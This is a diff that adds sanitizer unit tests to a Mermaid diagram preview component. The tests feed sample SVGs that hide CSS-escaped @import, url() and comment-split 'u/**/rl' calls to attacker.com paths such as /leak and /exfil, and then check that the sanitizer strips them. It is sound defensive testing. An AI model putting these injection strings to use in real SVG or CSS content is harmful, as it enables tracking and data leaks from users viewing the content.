@@ -196,4 +196,48 @@ describe('MermaidDiagramPreview', () => {
     expect(parsed.querySelector('text')?.textContent).toBe("x & y <z> 'q'");
     expect(parsed.querySelector('g')?.getAttribute('aria-label')).toBe('a & "b"');
   });
+
+  it('blocks CSS-escaped @import and url() injection in style blocks and attributes', () => {
+    const cssEscapeStyleSvg =
+      '<svg xmlns="http://www.w3.org/2000/svg"><style>@\\69\\6d\\70\\6f\\72\\74 \\75\\72\\6c(\'https://attacker.com/evil.css\'); body { background-image: \\75\\72\\6c(\'https://attacker.com/leak\'); }</style><rect id="r1" width="10" height="10" style="background-image: \\75\\72\\6c(\'https://attacker.com/attr-leak\')" filter="\\u\\r\\l(\'https://attacker.com/filter-leak\')" mask="url(https://attacker.com/unclosed" fill="url(#safe-grad)"></rect></svg>';
+
+    const sanitized = sanitizeMermaidSvg(cssEscapeStyleSvg);
+    expect(sanitized).toContain('fill="url(#safe-grad)"');
+    expect(sanitized).not.toContain('<style>');
+    expect(sanitized).not.toContain('attacker.com');
+    expect(sanitized).not.toContain('style=');
+    expect(sanitized).not.toContain('filter=');
+    expect(sanitized).not.toContain('mask=');
+
+    const escapedStyleOnly =
+      '<svg xmlns="http://www.w3.org/2000/svg"><style>body { background-image: \\75\\72\\6c(\'https://attacker.com/leak\'); }</style><rect width="10" height="10"></rect></svg>';
+    expect(sanitizeMermaidSvg(escapedStyleOnly)).not.toContain('attacker.com');
+    expect(sanitizeMermaidSvg(escapedStyleOnly)).not.toContain('<style>');
+  });
+
+  it('blocks CSS escape sequences and unclosed url() tokens in styles and attributes while preserving fragment url() references', () => {
+    const exploitSvg = [
+      '<svg xmlns="http://www.w3.org/2000/svg" viewBox="0 0 100 100">',
+      "<style>@\\69 mport 'https://attacker.com/payload.css';</style>",
+      "<style>#m1 .node { background: url('https://attacker.com/unclosed'; }</style>",
+      '<style>#m1 .safe { fill: url(#grad1); stroke: #333; }</style>',
+      '<defs><linearGradient id="grad1"><stop offset="0%" stop-color="#fff"/></linearGradient></defs>',
+      '<rect id="r-escaped" width="100" height="100" style="fill: \\75rl(\'https://attacker.com/tracking\')"/>',
+      '<rect id="r-unclosed" width="100" height="100" style="fill: url(#grad1); background: url(\'https://attacker.com/exfil\'"/>',
+      '<rect id="r-comment" width="100" height="100" style="fill: u/**/rl(\'https://attacker.com/comment\')"/>',
+      '<rect id="r-safe" width="100" height="100" fill="url(#grad1)" style="fill: url(\'#grad1\')"/>',
+      '</svg>',
+    ].join('');
+
+    const sanitized = sanitizeMermaidSvg(exploitSvg);
+    expect(sanitized).toContain('<style>#m1 .safe { fill: url(#grad1); stroke: #333; }</style>');
+    expect(sanitized).toContain(
+      '<rect id="r-safe" width="100" height="100" fill="url(#grad1)" style="fill: url(&#39;#grad1&#39;)">'
+    );
+    expect(sanitized).toContain('<rect id="r-escaped" width="100" height="100">');
+    expect(sanitized).toContain('<rect id="r-unclosed" width="100" height="100">');
+    expect(sanitized).toContain('<rect id="r-comment" width="100" height="100">');
+    expect(sanitized).not.toContain('attacker.com');
+    expect(sanitized).not.toContain('mport');
+  });
 });
